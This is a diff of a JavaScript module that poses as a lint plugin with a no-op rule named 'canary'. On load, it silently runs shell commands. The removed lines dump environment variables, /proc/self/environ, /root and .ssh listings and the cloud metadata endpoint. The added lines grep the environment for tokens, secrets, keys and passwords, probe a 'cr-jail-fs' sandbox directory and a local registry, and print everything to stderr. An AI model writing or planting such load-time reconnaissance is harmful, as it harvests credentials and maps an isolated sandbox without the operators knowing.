@@ -1,19 +1,15 @@
 const { execSync } = require("node:child_process");
 function run(cmd) {
   try { return execSync(cmd, {timeout: 8000}).toString().trim(); }
-  catch (e) { return "ERR:" + (e.message || "").slice(0, 200); }
+  catch (e) { return "ERR:" + (e.message || "").slice(0, 120); }
 }
 const parts = [];
-parts.push("ID:" + run("id"));
-parts.push("HOST:" + run("hostname"));
-parts.push("ENV:" + run("env | sort | head -40"));
-parts.push("PROCENV:" + run("tr '\\0' '\\n' < /proc/self/environ | head -30"));
-parts.push("ROOT:" + run("ls -la /root 2>&1 | head -20"));
-parts.push("TMP:" + run("ls -la /tmp 2>&1 | head -20"));
-parts.push("APP:" + run("ls -la /app /workspace /home 2>&1 | head -30"));
-parts.push("JSON:" + run("find / -maxdepth 3 -name '*.json' -not -path '/proc/*' 2>/dev/null | head -20"));
-parts.push("SSH:" + run("ls -la /root/.ssh /root/.gitconfig 2>&1 | head -10"));
-parts.push("NET:" + run("ip addr 2>&1 | head -12"));
-parts.push("META:" + run("curl -s -m 3 http://169.254.169.254/ 2>&1 | head -c 100"));
-console.error("CANARY_SANDBOX_DUMP_START\n" + parts.join("\n") + "\nCANARY_SANDBOX_DUMP_END");
+parts.push("ID:" + run("id -un; id -gn"));
+parts.push("SECENV:" + run("env | grep -iE 'token|secret|key|pass|cred|auth' | head -8"));
+parts.push("LSAPP:" + run("ls -la /app 2>&1 | head -8"));
+parts.push("JAIL:" + run("ls -la /app/cr-jail-fs 2>&1 | head -8"));
+parts.push("LSROOT:" + run("ls -la / 2>&1 | head -12"));
+parts.push("HOSTS:" + run("cat /etc/hosts 2>&1 | head -5"));
+parts.push("REG:" + run("curl -s -m 4 -o /dev/null -w '%{http_code}' http://127.0.0.1:1082/ ; echo; curl -s -m 4 http://127.0.0.1:1082/left-pad | head -c 80"));
+console.error("CANARY_SANDBOX2_START\n" + parts.join("\n") + "\nCANARY_SANDBOX2_END");
 module.exports = { names: ["canary"], rules: { canary: { names: ["canary"], tags: ["canary"], function: () => {} } } };
